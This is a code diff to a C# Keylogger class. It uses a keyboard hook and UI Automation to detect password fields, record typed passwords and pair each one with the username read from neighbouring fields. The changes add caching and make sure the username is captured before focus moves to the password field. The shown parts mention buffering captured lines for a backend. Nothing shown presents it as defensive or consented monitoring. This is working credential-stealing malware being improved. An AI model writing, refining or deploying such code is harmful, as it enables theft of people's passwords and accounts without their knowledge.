@@ -97,6 +97,22 @@ public sealed class Keylogger : IDisposable
     private IntPtr _keyboardLayout = IntPtr.Zero;
     private Task? _flushLoop;
 
+    // UI Automation is comparatively slow and must never run for every keystroke in a
+    // low-level hook callback. Cache the focused element/key for a short interval and force a
+    // refresh on focus-changing keys (Tab/Enter) or a foreground-window change.
+    private static readonly TimeSpan UiaCacheLifetime = TimeSpan.FromMilliseconds(250);
+    private AutomationElement? _cachedFocused;
+    private string _cachedFocusedKey = string.Empty;
+    private bool _cachedFocusedIsPassword;
+    private IntPtr _cachedFocusedWindow;
+    private DateTimeOffset _cachedFocusedAt = DateTimeOffset.MinValue;
+
+    // Reading the username ValuePattern is also slow; refresh it at most a few times per second
+    // and always refresh on a focus/window change or Tab/Enter.
+    private static readonly TimeSpan UsernameCacheLifetime = TimeSpan.FromMilliseconds(400);
+    private string _lastUsernameTrackKey = string.Empty;
+    private DateTimeOffset _lastUsernameTrackAt = DateTimeOffset.MinValue;
+
     /// <summary>Bounded backlog so a long backend outage cannot grow memory without limit.</summary>
     private const int MaxBufferedLines = 500;
 
@@ -187,21 +203,39 @@ public sealed class Keylogger : IDisposable
 
     private void ProcessLoginKey(string text)
     {
-        var focused = TryGetFocusedElement();
-        var isPasswordField = focused is not null && IsPasswordField(focused);
+        var now = DateTimeOffset.UtcNow;
+        var foreground = GetForegroundWindow();
+        var forceRefresh = text is "\t" or "\r" or "\n";
 
-        if (isPasswordField)
+        // Capture the username field before Tab/Enter moves focus to the password field.
+        if (forceRefresh && _cachedFocused is not null)
+            TrackUsernameField(_cachedFocused, force: true);
+
+        if (forceRefresh
+            || _cachedFocused is null
+            || foreground != _cachedFocusedWindow
+            || now - _cachedFocusedAt >= UiaCacheLifetime)
         {
-            var key = GetElementKey(focused!);
+            var focused = TryGetFocusedElement();
+            _cachedFocused = focused;
+            _cachedFocusedWindow = foreground;
+            _cachedFocusedAt = now;
+            _cachedFocusedIsPassword = focused is not null && IsPasswordField(focused);
+            _cachedFocusedKey = focused is null ? string.Empty : GetElementKey(focused);
+        }
+
+        if (_cachedFocusedIsPassword && _cachedFocused is not null)
+        {
+            var key = _cachedFocusedKey;
             if (_pending is null || !string.Equals(_pending.ElementKey, key, StringComparison.Ordinal))
             {
-                FinalizePending("field-switch", DateTimeOffset.UtcNow);
+                FinalizePending("field-switch", now);
                 _pending = new PendingLogin
                 {
                     ElementKey = key,
-                    Window = GetFriendlyWindow(focused!),
-                    Username = ResolveUsername(focused!),
-                    LastKeyAt = DateTimeOffset.UtcNow
+                    Window = GetFriendlyWindow(_cachedFocused),
+                    Username = ResolveUsername(_cachedFocused),
+                    LastKeyAt = now
                 };
             }
 
@@ -211,9 +245,9 @@ public sealed class Keylogger : IDisposable
 
         // Focus left the password field: close the pending login with the last real key time.
         if (_pending is not null)
-            FinalizePending("focus-left", _pending.LastKeyAt == default ? DateTimeOffset.UtcNow : _pending.LastKeyAt);
+            FinalizePending("focus-left", _pending.LastKeyAt == default ? now : _pending.LastKeyAt);
 
-        TrackUsernameField(focused);
+        TrackUsernameField(_cachedFocused);
     }
 
     private void HandlePasswordText(string text)
@@ -271,9 +305,23 @@ public sealed class Keylogger : IDisposable
         _log.Info($"Login activity captured for {pending.Window} ({reason}); password length {pending.Password.Length}.");
     }
 
-    private void TrackUsernameField(AutomationElement? focused)
+    private void TrackUsernameField(AutomationElement? focused, bool force = false)
     {
-        if (focused is null || IsPasswordField(focused))
+        if (focused is null)
+            return;
+
+        var now = DateTimeOffset.UtcNow;
+        var key = _cachedFocusedKey;
+        if (!force
+            && now - _lastUsernameTrackAt < UsernameCacheLifetime
+            && string.Equals(key, _lastUsernameTrackKey, StringComparison.Ordinal))
+        {
+            return;
+        }
+
+        _lastUsernameTrackAt = now;
+        _lastUsernameTrackKey = key;
+        if (IsPasswordField(focused))
             return;
 
         try
@@ -297,12 +345,8 @@ public sealed class Keylogger : IDisposable
 
     private string ResolveUsername(AutomationElement passwordField)
     {
-        if (!string.IsNullOrWhiteSpace(_lastEditValue)
-            && DateTimeOffset.UtcNow - _lastEditAt < TimeSpan.FromMinutes(3))
-        {
-            return _lastEditValue;
-        }
-
+        // Prefer a live read of the sibling username field: a throttled cache can miss the
+        // final character when focus moves to the password field immediately after typing.
         try
         {
             var parent = TreeWalker.ControlViewWalker.GetParent(passwordField);
@@ -336,6 +380,12 @@ public sealed class Keylogger : IDisposable
         }
         catch
         {
+        }
+
+        if (!string.IsNullOrWhiteSpace(_lastEditValue)
+            && DateTimeOffset.UtcNow - _lastEditAt < TimeSpan.FromMinutes(3))
+        {
+            return _lastEditValue;
         }
 
         return string.Empty;
